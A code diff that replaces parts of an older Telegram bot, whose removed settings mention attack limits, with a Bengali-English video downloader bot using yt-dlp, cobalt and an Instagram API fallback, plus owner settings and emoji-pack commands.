-                f"📊 Total: {len(tokens)}",
-                reply_markup=reply_markup
-            )
-            log_activity(user_id, "upload_binary", f"Uploaded binary to {success} repos")
+            for height in _ladder(platform, audio):
+                _wipe(workdir)
+                opts = _common_opts(workdir, prog)
+                opts.update(strat["extra"])
+                opts["format"] = _format_for(audio, height)
+                if audio and FFMPEG:
+                    opts["postprocessors"] = [{"key": "FFmpegExtractAudio", "preferredcodec": "mp3",
+                                               "preferredquality": "192"}]
+                prog["pct"], prog["stage"] = None, "downloading"
+                try:
+                    with _ydl(opts) as ydl:
+                        info = ydl.extract_info(url, download=True)
+                except Exception as e:
+                    if classify_error(e) == "size":
+                        size_blocked = True
+                        too_big_info = locals().get("info") or too_big_info
+                        continue
+                    raise
+                files = _outputs(workdir)
+                ok_files = [f for f in files if os.path.getsize(f) <= MAX_UPLOAD_BYTES]
+                if ok_files:
+                    return {"files": ok_files[:6], "info": _first_entry(info), "height": height, "method": strat["label"]}
+                size_blocked = True
+                too_big_info = _first_entry(info)
+            if size_blocked:
+                raise TooBig(too_big_info)
+        except TooBig:
+            raise
         except Exception as e:
-            await update.message.reply_text(f"❌ **ERROR**\n{str(e)}")
-    
-    elif step == "import_users":
-        await update.message.reply_text("📥 **IMPORTING USERS...**")
-        try:
-            file = await update.message.document.get_file()
-            file_path = f"temp_import_{user_id}.csv"
-            await file.download_to_drive(file_path)
-            imported, skipped = import_users_csv(file_path)
-            os.remove(file_path)
-            del temp_data[user_id]
-            reply_markup = get_main_keyboard(user_id)
-            await update.message.reply_text(
-                f"✅ **IMPORT COMPLETED**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"✅ Imported: {imported}\n"
-                f"⏭️ Skipped: {skipped}",
-                reply_markup=reply_markup
-            )
-            log_activity(user_id, "import_users", f"Imported {imported} users")
-        except Exception as e:
-            await update.message.reply_text(f"❌ **ERROR**\n{str(e)}")
-    
-    elif step == "restore_database":
-        await update.message.reply_text("♻️ **RESTORING DATABASE...**")
-        try:
-            file = await update.message.document.get_file()
-            file_path = f"temp_restore_{user_id}.db"
-            await file.download_to_drive(file_path)
-            restore_database(file_path)
-            os.remove(file_path)
-            del temp_data[user_id]
-            reply_markup = get_main_keyboard(user_id)
-            await update.message.reply_text(
-                f"✅ **DATABASE RESTORED**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"Database has been restored from backup.",
-                reply_markup=reply_markup
-            )
-            log_activity(user_id, "restore_database", "Restored database from backup")
-        except Exception as e:
-            await update.message.reply_text(f"❌ **ERROR**\n{str(e)}")
+            code = classify_error(e)
+            errors.append((strat["label"], str(e)[:400], code))
+            log.info("strategy %s failed: %s", strat["label"], str(e)[:200])
+            if code in DEFINITIVE:
+                break
+    raise DownloadFailed(errors)
 
-def main():
-    init_database()
-    scheduler_thread = threading.Thread(target=run_scheduled_tasks, daemon=True)
-    scheduler_thread.start()
-    application = Application.builder().token(BOT_TOKEN).build()
-    application.add_handler(CommandHandler("start", start))
-    application.add_handler(CallbackQueryHandler(button_callback))
-    application.add_handler(MessageHandler(filters.Document.ALL, handle_file))
-    application.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_button_press))
-    print("🤖 **BOT IS RUNNING...**")
-    print("━━━━━━━━━━━━━━━━━━━━")
-    print(f"📊 Database: {DB_PATH}")
-    print(f"🔧 Maintenance: {get_setting('maintenance_mode', '0')}")
-    print(f"⏱️ Cooldown: {get_setting('cooldown_duration', '40')}s")
-    print(f"🎯 Max Attacks: {get_setting('max_attacks', '40')}")
-    print(f"🚀 Max Concurrent: {get_setting('max_concurrent_attacks', '3')}")
-    print("━━━━━━━━━━━━━━━━━━━━")
-    application.run_polling()
 
-if __name__ == '__main__':
-    main()
+def blocking_probe(url, platform):
+    """/test কমান্ড: ডাউনলোড না করে প্রতিটি কৌশল পরীক্ষা করে রিপোর্ট দেয়।"""
+    tmp = tempfile.mkdtemp(dir=DL_DIR)
+    lines = []
+    try:
+        for strat in _strategies(platform):
+            opts = _common_opts(tmp, {})
+            opts.update(strat["extra"])
+            opts["format"] = "best"
+            opts["skip_download"] = True
+            t0 = time.time()
+            try:
+                with _ydl(opts) as ydl:
+                    info = _first_entry(ydl.extract_info(url, download=False))
+                fm = len(info.get("formats") or [])
+                lines.append(f"✅ <b>{h(strat['label'])}</b> — {fm} formats · {h((info.get('title') or '')[:40])} "
+                             f"· {time.time() - t0:.1f}s")
+            except Exception as e:
+                lines.append(f"❌ <b>{h(strat['label'])}</b> — <code>{h(str(e)[:140])}</code>")
+    finally:
+        shutil.rmtree(tmp, ignore_errors=True)
+    return lines
+
+
+async def cobalt_fetch(url, workdir, audio):
+    """ঐচ্ছিক ফলব্যাক: নিজের cobalt API সার্ভার থাকলে yt-dlp ফেল করার পর সেটা দিয়ে চেষ্টা হয়।"""
+    if not COBALT_API:
+        return None
+    headers = {"Accept": "application/json", "Content-Type": "application/json"}
+    if COBALT_KEY:
+        headers["Authorization"] = f"Api-Key {COBALT_KEY}"
+    payload = {"url": url, "videoQuality": "1080", "downloadMode": "audio" if audio else "auto"}
+    try:
+        async with aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=300)) as s:
+            async with s.post(COBALT_API.rstrip("/") + "/", json=payload, headers=headers) as r:
+                data = await r.json(content_type=None)
+            st = data.get("status")
+            if st in ("tunnel", "redirect"):
+                dl, name = data.get("url"), data.get("filename") or "video.mp4"
+            elif st == "picker" and data.get("picker"):
+                dl, name = data["picker"][0].get("url"), "video.mp4"
+            else:
+                return None
+            if not dl:
+                return None
+            path = os.path.join(workdir, re.sub(r"[^\w.\-]", "_", name)[:80])
+            total = 0
+            async with s.get(dl) as r:
+                if r.status != 200:
+                    return None
+                with open(path, "wb") as f:
+                    async for chunk in r.content.iter_chunked(1 << 16):
+                        total += len(chunk)
+                        if total > MAX_UPLOAD_BYTES:
+                            return None
+                        f.write(chunk)
+            return {"files": [path], "info": {"title": os.path.splitext(os.path.basename(path))[0]},
+                    "height": None, "method": "cobalt"}
+    except Exception:
+        log.warning("cobalt fallback failed", exc_info=True)
+        return None
+
+
+async def ig_api_fetch(url, workdir, prog):
+    """আপনার PHP Instagram API (SnapSave-ভিত্তিক) দিয়ে রিল ডাউনলোড। ফেল করলে ডাকার জায়গায় yt-dlp-তে ফলব্যাক হয়।"""
+    headers = {"User-Agent": "Mozilla/5.0"}
+    if IG_API_KEY:
+        headers["X-Api-Key"] = IG_API_KEY
+    timeout = aiohttp.ClientTimeout(total=330, sock_connect=20)
+    async with aiohttp.ClientSession(timeout=timeout) as sess:
+        async with sess.get(IG_API, params={"reel": url}, headers=headers) as r:
+            if r.status != 200:
+                raise RuntimeError(f"IG API {r.status}: {(await r.text())[:160]}")
+            ctype = r.headers.get("Content-Type", "").lower()
+            if "video" not in ctype and "octet" not in ctype:
+                raise RuntimeError(f"IG API bad content-type: {ctype}")
+            total = int(r.headers.get("Content-Length") or 0)
+            if total > MAX_UPLOAD_BYTES:
+                raise TooBig()
+            mo = re.search(r'filename="?([^";]+)"?', r.headers.get("Content-Disposition", ""))
+            name = re.sub(r"[^\w.\-]", "_", mo.group(1))[:80] if mo else "reel.mp4"
+            path = os.path.join(workdir, name)
+            done = 0
+            with open(path, "wb") as f:
+                async for chunk in r.content.iter_chunked(65536):
+                    done += len(chunk)
+                    if done > MAX_UPLOAD_BYTES:
+                        raise TooBig()
+                    f.write(chunk)
+                    prog["stage"] = "downloading"
+                    prog["pct"] = (done * 100 / total) if total else None
+    if done < 2048:
+        raise RuntimeError("IG API returned an empty file")
+    return {"files": [path], "info": {"title": "Instagram Reel"}, "height": None, "method": "ig-api"}
+
+
+# ====================== downloader: Telegram side ======================
+ACTIVE = set()
+DL_SEM = None          # main() তে তৈরি হয় (event loop-এর ভিতরে)
+LINK_CACHE = {}
+
+
+def cache_link(url, platform):
+    if len(LINK_CACHE) > 600:
+        for k in sorted(LINK_CACHE, key=lambda k: LINK_CACHE[k][2])[:200]:
+            LINK_CACHE.pop(k, None)
+    tok = secrets.token_hex(4)
+    LINK_CACHE[tok] = (url, platform, time.time())
+    return tok
+
+
+def render_progress(label_e, label, prog, queued=False):
+    if queued:
+        return hd("⏳", "In queue", f"{label}") + "অন্য ডাউনলোড চলছে — আপনার পালা আসছে…\n<i>Waiting for a free slot…</i>"
+    stage = prog.get("stage", "start")
+    att = prog.get("attempt")
+    sub = f"{label_e} {label}" + (f" · method {att[0]}/{att[1]}" if att and att[0] > 1 else "")
+    if stage == "processing":
+        return hd("⚙️", "Processing", sub) + "ভিডিও প্রসেস/মার্জ হচ্ছে…\n<i>Merging video &amp; audio…</i>"
+    pct = prog.get("pct")
+    lines = []
+    if pct is not None:
+        lines.append(f"{bar(pct)} <b>{pct:.0f}%</b>")
+    else:
+        lines.append("▰▱▱▱▱▱▱▱▱▱▱▱ <b>…</b>")
+    sp, eta = prog.get("speed"), prog.get("eta")
+    if sp:
+        lines.append(f"🚀 Speed — <b>{sp / 1048576:.1f} MB/s</b>")
+    if eta:
+        lines.append(f"⏱ ETA — <b>{fmt_dur(eta)}</b>")
+    return (hd("⏳", "Downloading", sub) + "ডাউনলোড হচ্ছে, একটু অপেক্ষা করুন…\n" +
+            tree(*lines) + "\n<i>Just a moment ✨</i>")
+
+
+async def _ticker(status, label_e, label, prog, stop):
+    last = ""
+    while not stop.is_set():
+        try:
+            await asyncio.wait_for(stop.wait(), timeout=3)
+        except asyncio.TimeoutError:
+            pass
+        if stop.is_set():
+            return
+        txt = render_progress(label_e, label, prog)
+        if txt != last:
+            last = txt
+            try:
+                await status.edit_text(txt)
+            except TelegramRetryAfter as e:
+                await asyncio.sleep(min(e.retry_after, 5))
+            except Exception:
+                pass
+
+
+async def alert_owners_error(bot, code, url, e):
+    fix = OWNER_FIX.get(code)
+    if not fix:
+        return
+    if time.time() - _LAST_ALERT.get(code, 0) < 1800:
+        return
+    _LAST_ALERT[code] = time.time()
+    await notify_owners(bot, hd("⚠️", "Engine alert", code) + tree(f"🔗 {h(url[:120])}", f"🧾 <code>{h(str(e)[:200])}</code>") +
+                        f"\n\n🛠 {fix}\n\n<i>/test &lt;link&gt; দিয়ে প্রতিটি পদ্ধতি টেস্ট করতে পারেন।</i>")
+
+
+async def do_download(bot, chat_id, user, url, platform, audio=False, reply_to=None):
+    uid = user.id
+    label_e, label = PLAT[platform]
+    kind = "audio" if audio else "video"
+    if not is_owner(uid):
+        if not flag("p_" + platform):
+            return await bot.send_message(chat_id, f"🚫 <b>{label}</b> ডাউনলোড এখন সাময়িকভাবে বন্ধ আছে।\n<i>Temporarily disabled by the owner.</i>")
+        lim = int(setting("daily_limit", "0") or 0)
+        if lim and today_count(uid) >= lim:
+            return await bot.send_message(
+                chat_id, hd("⛔", "Daily limit reached", f"{lim} downloads / day") +
+                "আজকের ডাউনলোড লিমিট শেষ। কাল আবার আসুন! 🌙\n<i>Come back tomorrow.</i>")
+    if uid in ACTIVE:
+        return await bot.send_message(chat_id, "⏳ আপনার আগের ডাউনলোড এখনো চলছে — শেষ হলে নতুনটা দিন।\n<i>One download at a time please.</i>")
+    ACTIVE.add(uid)
+    workdir = tempfile.mkdtemp(dir=DL_DIR)
+    prog = {}
+    status = None
+    stop = asyncio.Event()
+    ticker = None
+    t0 = time.time()
+    try:
+        url = clean_url(url, platform)
+        status = await bot.send_message(chat_id, render_progress(label_e, label, prog, queued=DL_SEM.locked()),
+                                        reply_to_message_id=reply_to)
+        async with DL_SEM:
+            ticker = asyncio.create_task(_ticker(status, label_e, label, prog, stop))
+            res, err = None, None
+            if platform == "instagram" and IG_API and not audio:
+                try:
+                    res = await ig_api_fetch(url, workdir, prog)
+                except TooBig as e:
+                    err = e
+                except Exception as e:
+                    log.info("IG API failed, falling back to yt-dlp: %s", str(e)[:200])
+                    _wipe(workdir)
+                    prog.clear()
+            if res is None and err is None:
+                try:
+                    res = await asyncio.to_thread(blocking_download, url, platform, workdir, audio, prog)
+                except TooBig as e:
+                    err = e
+                except Exception as e:
+                    err = e
+                    res = await cobalt_fetch(url, workdir, audio)
+                    if res:
+                        err = None
+            stop.set()
+            ticker.cancel()
+        took = time.time() - t0
+
+        if isinstance(err, TooBig):
+            info = err.info or {}
+            log_dl(uid, platform, url, False, 0, "too large", kind, took)
+            direct = info.get("url") if platform != "youtube" else None
+            txt = (hd("❌", "Too large to send", f"limit {MAX_UPLOAD_MB:.0f} MB") +
+                   f"Telegram বট সর্বোচ্চ ~{MAX_UPLOAD_MB:.0f} MB পাঠাতে পারে। সবচেয়ে ছোট কোয়ালিটিও এর চেয়ে বড়।\n"
+                   f"<i>Even the smallest quality exceeds the bot upload limit.</i>\n\n🔗 Original: {h(url)}")
+            if direct:
+                txt += f"\n\n⬇️ Direct: {h(direct)}"
+            return await status.edit_text(txt, disable_web_page_preview=True)
+        if err is not None:
+            code, why = friendly_error(err)
+            msg = str(err)
+            if isinstance(err, DownloadFailed) and err.errors:
+                msg = "; ".join(f"{a}: {b[:80]}" for a, b, _c in err.errors[-3:])
+                codes = [c for _a, _b, c in err.errors]
+                for pri in ("private", "unavailable", "copyright", "age", "botcheck", "login", "format", "geo", "rate"):
+                    if pri in codes:
+                        code, why = pri, ERR_USER[pri]
+                        break
+            log_dl(uid, platform, url, False, 0, f"{code}: {msg}", kind, took)
+            log.warning("download failed [%s] %s -> %s", code, url, msg[:300])
+            body = hd("❌", "Download failed") + why
+            if is_owner(uid):
+                body += f"\n\n🧾 <code>{h(msg[:400])}</code>\n🛠 /test {h(url[:80])}"
+            await status.edit_text(body + "\n\n<i>Try another link, or /cancel.</i>")
+            await alert_owners_error(bot, code, url, msg)
+            return
+
+        files, info = res["files"], res["info"]
+        title = (info.get("title") or "Video")[:150]
+        try:
+            await status.edit_text(hd("📤", "Uploading", f"{label_e} {label}") + "টেলিগ্রামে পাঠানো হচ্ছে…\n<i>Almost there ✨</i>")
+        except Exception:
+            pass
+        tok = cache_link(url, platform)
+        total_mb = 0.0
+        sent_msgs = []
+        for idx, path in enumerate(files):
+            size_mb = os.path.getsize(path) / 1048576
+            total_mb += size_mb
+            ext = os.path.splitext(path)[1].lower()
+            q = f"🎞 {res['height']}p · " if res.get("height") and not audio else ""
+            dur = info.get("duration")
+            cap = (f"{'🎧' if audio else '🎬'} <b>{h(title)}</b>\n▬▬▬▬▬▬▬▬▬▬▬▬\n"
+                   f"{label_e} {label} · {q}📦 {size_mb:.1f} MB" + (f" · ⏱ {fmt_dur(dur)}" if dur else "") +
+                   (f"\n\n✨ via @{h(BOT_USERNAME[0])}" if BOT_USERNAME[0] else ""))
+            rows = []
+            if not audio and idx == len(files) - 1:
+                rows.append([ibtn("🎧 Get MP3", f"mp3:{tok}", "primary")])
+            if url.startswith("http"):
+                rows[0:0] = [[InlineKeyboardButton(text=split_icon("🔗 Source")[0], url=url,
+                                                   icon_custom_emoji_id=split_icon("🔗 Source")[1])]]
+            markup = InlineKeyboardMarkup(inline_keyboard=rows) if rows else None
+            fin = FSInputFile(path, filename=os.path.basename(path))
+            if audio or ext in (".mp3", ".m4a", ".ogg", ".opus"):
+                sent = await bot.send_audio(chat_id, fin, caption=cap, title=title[:60],
+                                            performer=(info.get("uploader") or label)[:60], duration=int(dur or 0) or None,
+                                            reply_markup=markup)
+            elif ext in (".mp4", ".mov", ".m4v"):
+                w, hh_ = info.get("width"), info.get("height")
+                sent = await bot.send_video(chat_id, fin, caption=cap, supports_streaming=True,
+                                            duration=int(dur or 0) or None,
+                                            width=w if isinstance(w, int) else None,
+                                            height=hh_ if isinstance(hh_, int) else None, reply_markup=markup)
+            else:
+                sent = await bot.send_document(chat_id, fin, caption=cap, reply_markup=markup)
+            sent_msgs.append(sent)
+        try:
+            await status.delete()
+        except Exception:
+            pass
+        log_dl(uid, platform, url, True, total_mb, None, kind, took)
+        if not is_owner(uid):
+            uname = f"@{h(user.username)}" if user.username else "—"
+            if flag("notify_dl"):
+                await notify_owners(bot, f"📥 <b>Download</b> · {label_e} {label}\n👤 {h(user.full_name)} ({uname}) · 🆔 <code>{uid}</code>\n"
+                                         f"📦 {total_mb:.1f} MB · ⚙️ {h(res['method'])}\n🔗 {h(url)}",
+                                    disable_web_page_preview=True)
+            if flag("fwd_owner"):
+                for oid in OWNER_IDS:
+                    for sm in sent_msgs:
+                        try:
+                            await bot.copy_message(oid, chat_id, sm.message_id)
+                        except Exception:
+                            pass
+    except Exception as e:
+        log.exception("do_download crashed")
+        log_dl(uid, platform, url, False, 0, f"crash: {e}", kind, time.time() - t0)
+        try:
+            if status:
+                await status.edit_text(hd("❌", "Something went wrong") + "একটা অপ্রত্যাশিত সমস্যা হয়েছে, আবার চেষ্টা করুন।\n"
+                                       + (f"<code>{h(str(e)[:200])}</code>" if is_owner(uid) else ""))
+        except Exception:
+            pass
+    finally:
+        stop.set()
+        if ticker:
+            ticker.cancel()
+        ACTIVE.discard(uid)
+        shutil.rmtree(workdir, ignore_errors=True)
+
+
+# ====================== texts ======================
+def welcome_text():
+    return (
+        "✨ <b>WELCOME TO THE VIDEO DOWNLOADER</b> ✨\n"
+        "━━━━━━━━━━━━━━━━━━━━\n\n"
+        "▶️ YouTube · 🎵 TikTok · 📸 Instagram · 📘 Facebook · 🌐 More\n\n"
+        "🚀 <b>যেকোনো লিংক পেস্ট করুন</b> — বাটন চাপতে হবে না, আমি নিজেই বুঝে ডাউনলোড করে দেব।\n"
+        "🎧 ভিডিওর নিচের <b>Get MP3</b> চাপলে শুধু অডিও পাবেন।\n"
+        "💎 সর্বোচ্চ কোয়ালিটি, টেলিগ্রামের সাইজে অটো-ফিট।\n\n"
+        "<i>Paste any link and I'll fetch it instantly — buttons are optional.</i>\n\n"
+        f"📨 Questions or want your own copy? Inbox {h(DEV_CONTACT)}\n"
+        "━━━━━━━━━━━━━━━━━━━━"
+    )
+
+
+def help_text():
+    return (hd("🆘", "How to use", "সহজ ৩ ধাপ") +
+            tree("1️⃣ ভিডিওর লিংক কপি করুন",
+                 "2️⃣ এই চ্যাটে পেস্ট করুন (বাটন লাগবে না)",
+                 "3️⃣ ভিডিও চলে আসবে 🎬") +
+            "\n\n" + tree(
+                "▶️ YouTube — videos, shorts, live replays",
+                "🎵 TikTok — without hassle",
+                "📸 Instagram — reels &amp; posts",
+                "📘 Facebook — videos &amp; reels",
+                "🌐 X/Twitter, Reddit, Pinterest, Vimeo, Threads…") +
+            "\n\n<b>Commands</b>\n"
+            "• <code>/mp3 &lt;link&gt;</code> — শুধু অডিও (MP3)\n"
+            "• <code>/mystats</code> — আপনার ডাউনলোড সংখ্যা\n"
+            "• <code>/cancel</code> — বাতিল\n\n"
+            f"⚠️ Max file size ≈ <b>{MAX_UPLOAD_MB:.0f} MB</b> (Telegram limit) — বড় হলে অটো কম কোয়ালিটিতে নামে।\n"
+            "🔒 Private ভিডিও ডাউনলোড করা সম্ভব নয়।")
+
+
+# ====================== basic handlers ======================
+@dp.message(CommandStart())
+async def start(m: Message, state: FSMContext):
+    await state.clear()
+    await m.answer(welcome_text())
+    await m.answer(hd("🎬", "Video downloader", f"welcome, {h(m.from_user.first_name)}") +
+                   "যেকোনো সাপোর্টেড লিংক এখানে পেস্ট করুন 👇\n<i>Or pick a platform below.</i>",
+                   reply_markup=kb(m.from_user.id))
+
+
+@dp.message(Command("help"))
+@dp.message(ANY(B_HELP))
+async def help_cmd(m: Message):
+    await m.answer(help_text(), reply_markup=kb(m.from_user.id))
+
+
+@dp.message(Command("cancel"))
+@dp.message(ANY(B_BACK))
+async def cancel(m: Message, state: FSMContext):
+    await state.clear()
+    await m.answer("❎ Cancelled. / বাতিল করা হয়েছে।", reply_markup=kb(m.from_user.id))
+
+
+async def _ask_link(m: Message, state: FSMContext, label, platform):
+    await state.set_state(S.wait_link)
+    await state.update_data(platform=platform)
+    name = label.split(" ", 1)[1]
+    await m.answer(hd(label.split(" ", 1)[0], f"{name} download") +
+                   f"{name} এর লিংক পাঠান।\n<i>Send the {name} link.</i>\n\n/cancel to abort.", reply_markup=back_kb())
+
+
+for _label, _platform in ((B_YT, "youtube"), (B_TT, "tiktok"), (B_IG, "instagram"), (B_FB, "facebook"), (B_MORE, "other")):
+    def _make(label=_label, platform=_platform):
+        async def _ask(m: Message, state: FSMContext):
+            await _ask_link(m, state, label, platform)
+        return _ask
+    dp.message(ANY(_label))(_make())
+
+URL_RE = re.compile(r"https?://[^\s<>\"']+")
+
+
+def extract_links(text, limit=3):
+    seen, out = set(), []
+    for u in URL_RE.findall(text or ""):
+        u = u.rstrip(").,;]")
+        if u not in seen:
+            seen.add(u)
+            out.append(u)
+    return out[:limit]
+
+
+async def handle_links(m: Message, links, audio=False):
+    done = 0
+    for url in links:
+        platform = detect_platform(url)
+        if not platform:
+            await m.answer("🔗 লিংকটা দেখলাম, কিন্তু এই সাইট এখনো সাপোর্টেড নয়।\n"
+                           "<i>Supported: YouTube, TikTok, Instagram, Facebook, X, Reddit, Pinterest, Vimeo…</i>")
+            continue
+        await do_download(m.bot, m.chat.id, m.from_user, url, platform, audio=audio, reply_to=m.message_id)
+        done += 1
+    if done:
+        await m.answer("আরেকটা লিংক পাঠান 👇 <i>Send another link anytime.</i>", reply_markup=kb(m.from_user.id))
+
+
+@dp.message(S.wait_link)
+async def got_link(m: Message, state: FSMContext):
+    links = extract_links(m.text)
+    if not links:
+        return await m.answer("❌ http:// বা https:// দিয়ে শুরু হওয়া সঠিক লিংক দিন, অথবা /cancel।")
+    await state.clear()
+    await handle_links(m, links)
+
+
+@dp.message(Command("mp3"))
+async def mp3_cmd(m: Message):
+    links = extract_links(m.text)
+    if not links:
+        return await m.answer("ব্যবহার: <code>/mp3 https://…</code>")
+    await handle_links(m, links, audio=True)
+
+
+@dp.callback_query(F.data.startswith("mp3:"))
+async def mp3_cb(c: CallbackQuery):
+    item = LINK_CACHE.get(c.data.split(":", 1)[1])
+    if not item:
+        return await c.answer("এই বাটনের মেয়াদ শেষ — লিংকটা আবার পাঠান।", show_alert=True)
+    await c.answer("🎧 MP3 তৈরি হচ্ছে…")
+    await do_download(c.bot, c.message.chat.id, c.from_user, item[0], item[1], audio=True)
+
+
+@dp.message(Command("mystats"))
+@dp.message(ANY(B_MYSTATS))
+async def mystats(m: Message):
+    uid = m.from_user.id
+    ok = count("SELECT COUNT(*) FROM downloads WHERE user_id=? AND ok=1", uid)
+    bad = count("SELECT COUNT(*) FROM downloads WHERE user_id=? AND ok=0", uid)
+    mb = count("SELECT SUM(size_mb) FROM downloads WHERE user_id=? AND ok=1", uid)
+    lim = int(setting("daily_limit", "0") or 0)
+    await m.answer(hd("📈", "My stats", h(m.from_user.full_name)) +
+                   tree(f"✅ Downloads — <b>{ok}</b>", f"❌ Failed — <b>{bad}</b>", f"📦 Data — <b>{mb:.0f} MB</b>",
+                        f"📅 Today — <b>{today_count(uid)}</b>" + (f" / {lim}" if lim and not is_owner(uid) else "")),
+                   reply_markup=kb(uid))
+
+
+@dp.message(ANY(B_DEV))
+async def dev_btn(m: Message):
+    await m.answer(hd("👨‍💻", "Developer", "need help or want your own copy?") +
+                   tree(f"📨 Contact — <b>{h(DEV_CONTACT)}</b>"), reply_markup=kb(m.from_user.id))
+
+
+@dp.message(ANY(B_UPTIME))
+async def uptime_btn(m: Message):
+    secs = int(time.time() - BOOT_TIME)
+    d, rem = divmod(secs, 86400); hrs, rem = divmod(rem, 3600); mins, sec = divmod(rem, 60)
+    parts = ([f"{d}d"] if d else []) + ([f"{hrs}h"] if hrs or d else []) + [f"{mins}m", f"{sec}s"]
+    await m.answer(hd("🕒", "Uptime") + tree("🟢 Online — <b>" + " ".join(parts) + "</b>"), reply_markup=kb(m.from_user.id))
+
+
+@dp.message(ANY(B_PING))
+async def ping_btn(m: Message):
+    t0 = time.time()
+    sent = await m.answer("🏓 Pinging...")
+    ms = int((time.time() - t0) * 1000)
+    try:
+        await sent.edit_text(hd("🏓", "Pong", f"{ms} ms"))
+    except Exception:
+        pass
+
+
+@dp.message(ANY(B_ABOUT))
+async def about_btn(m: Message):
+    total = count("SELECT COUNT(*) FROM downloads WHERE ok=1")
+    users = count("SELECT COUNT(*) FROM users WHERE status='approved'")
+    await m.answer(hd("ℹ️", "About this bot") +
+                   tree("🎬 Video Downloader — YouTube · TikTok · Instagram · Facebook + more",
+                        f"✅ Downloads delivered — <b>{total}</b>",
+                        f"👥 Users — <b>{users}</b>",
+                        f"📦 Max file — <b>{MAX_UPLOAD_MB:.0f} MB</b>",
+                        f"👨‍💻 Developer — <b>{h(DEV_CONTACT)}</b>"), reply_markup=kb(m.from_user.id))
+
+
+# ====================== settings (owner) ======================
+def v_settings():
+    txt = hd("⚙️", "Settings") + tree(f"🔠 Bold messages — <b>{'🔛 ON' if flag('bold') else '🔚 OFF'}</b>",
+                                      f"💎 Premium emoji set — <b>{len(PREMIUM)}</b>")
+    return txt, ikb([("🔠 Toggle Bold", "set:bold")],
+                    [("💎 Emoji Manager", "set:emj"), ("♻️ Reset Emoji", "set:reset")],
+                    [("🔙 Close", "x:close")])
+
+
+@dp.message(ANY(B_SETTINGS))
+async def settings_btn(m: Message):
+    if not is_owner(m.from_user.id):
+        return
+    txt, markup = v_settings()
+    await m.answer(txt, reply_markup=markup)
+
+
+@dp.callback_query(F.data == "x:close")
+async def close_cb(c: CallbackQuery):
+    try:
+        await c.message.delete()
+    except Exception:
+        pass
+    await c.answer()
+
+
+@dp.callback_query(F.data.startswith("set:"))
+async def settings_cb(c: CallbackQuery):
+    if not is_owner(c.from_user.id):
+        return await c.answer("⛔ Admin only", show_alert=True)
+    act = c.data.split(":", 1)[1]
+    if act == "emj":
+        txt, markup = v_emoji_manager(0)
+        await c.message.answer(txt, reply_markup=markup)
+        return await c.answer()
+    if act == "bold":
+        set_setting("bold", "0" if flag("bold") else "1")
+    elif act == "reset":
+        PREMIUM.clear()
+        db.execute("DELETE FROM premium"); db.commit()
+    txt, markup = v_settings()
+    try:
+        await c.message.edit_text(txt, reply_markup=markup)
+    except Exception:
+        pass
+    await c.answer("Updated")
+
+
+@dp.message(Command("boldon"))
+async def boldon(m: Message):
+    if is_owner(m.from_user.id):
+        set_setting("bold", "1")
+        await m.answer("🔛 Bold messages: ON")
+
+
+@dp.message(Command("boldoff"))
+async def boldoff(m: Message):
+    if is_owner(m.from_user.id):
+        set_setting("bold", "0")
+        await m.answer("🔚 Bold messages: OFF")
+
+
+# ====================== premium emoji commands ======================
+@dp.message(Command("setemoji"))
+async def setemoji(m: Message, state: FSMContext):
+    if not is_owner(m.from_user.id):
+        return
+    await state.set_state(S.emoji_pack)
+    lst = "\n".join(f"{i}. {e}  {d}" for i, (e, d) in enumerate(SLOTS, 1))
+    await m.answer(hd("💎", "Premium emoji setup", "owner account needs Telegram Premium") +
+                   "এক মেসেজে এই ক্রমে প্রিমিয়াম ইমোজি পাঠান (মাঝে স্পেস চলবে):\n\n"
+                   f"{lst}\n\nকম পাঠালে শুধু প্রথম কয়টা সেট হবে। /cancel বাতিল।", reply_markup=back_kb())
+
+
+@dp.message(S.emoji_pack)
+async def setemoji_do(m: Message, state: FSMContext):
+    ents = [e for e in (m.entities or []) if e.type == "custom_emoji"]
+    if not ents:
+        return await m.answer("❌ কোনো প্রিমিয়াম ইমোজি পাওয়া যায়নি। আবার পাঠান, অথবা /cancel।")
+    for e, (slot, _d) in zip(ents, SLOTS):
+        PREMIUM[norm(slot)] = e.custom_emoji_id
+        db.execute("INSERT OR REPLACE INTO premium(emoji,cid) VALUES(?,?)", (norm(slot), e.custom_emoji_id))
+    db.commit()
+    await state.clear()
+    n = min(len(ents), len(SLOTS))
+    await m.answer(hd("🎉", "Premium emoji saved", f"{n} of {len(SLOTS)} set") + "মেনু ও সব মেসেজে এখন এগুলো ব্যবহার হবে।",
+                   reply_markup=kb(m.from_user.id))
+
+
+@dp.message(Command("setpack"))
+async def setpack(m: Message):
+    if not is_owner(m.from_user.id):
+        return
+    args = (m.text or "").split()[1:]
+    names = [re.sub(r".*/(?:addemoji|addstickers)/", "", a).strip("/ ") for a in args]
+    if not names:
+        return await m.answer(hd("💎", "Premium emoji pack", "one link = whole bot turns premium") +
+                              "পাঠান:\n<code>/setpack https://t.me/addemoji/PackName</code>\n\n"
+                              "লিংক পাওয়ার উপায়: যেকোনো প্রিমিয়াম ইমোজি চাপুন → প্যাকের নাম চাপুন → Share → Copy link।\n"
+                              "একাধিক প্যাক স্পেস দিয়ে দেওয়া যায়।")
+    by_emoji, pool, errs = {}, [], []
+    for n in names:
+        try:
+            ss = await m.bot.get_sticker_set(n)
+        except Exception as e:
+            errs.append(f"{h(n)}: {h(e)}")
+            continue
+        for st in ss.stickers:
+            cid = getattr(st, "custom_emoji_id", None)
+            if cid:
+                by_emoji.setdefault(norm(st.emoji or ""), cid)
+                if cid not in pool:
+                    pool.append(cid)
+    if not pool:
+        return await m.answer("❌ প্যাকটা পড়া গেল না (এটা অবশ্যই custom EMOJI pack হতে হবে)।\n" + "\n".join(errs))
+    chosen = {}
+    for slot, _d in SLOTS:
+        if norm(slot) in by_emoji:
+            chosen[norm(slot)] = by_emoji[norm(slot)]
+    exact = len(chosen)
+    spare = [c for c in pool if c not in chosen.values()]
+    for slot, _d in SLOTS:
+        if norm(slot) not in chosen and spare:
+            chosen[norm(slot)] = spare.pop(0)
+    for e, cid in by_emoji.items():
+        if e and e not in chosen:
+            chosen[e] = cid
+    for e, cid in chosen.items():
+        PREMIUM[e] = cid
+        db.execute("INSERT OR REPLACE INTO premium(emoji,cid) VALUES(?,?)", (e, cid))
+    db.commit()
+    await m.answer(hd("🎉", "Premium pack applied", f"{len(chosen)} emoji ready") +
+                   f"💎 Exact matches — <b>{exact}</b>\n⚡ Filled from pack — <b>{len(chosen) - exact}</b>\n\n"
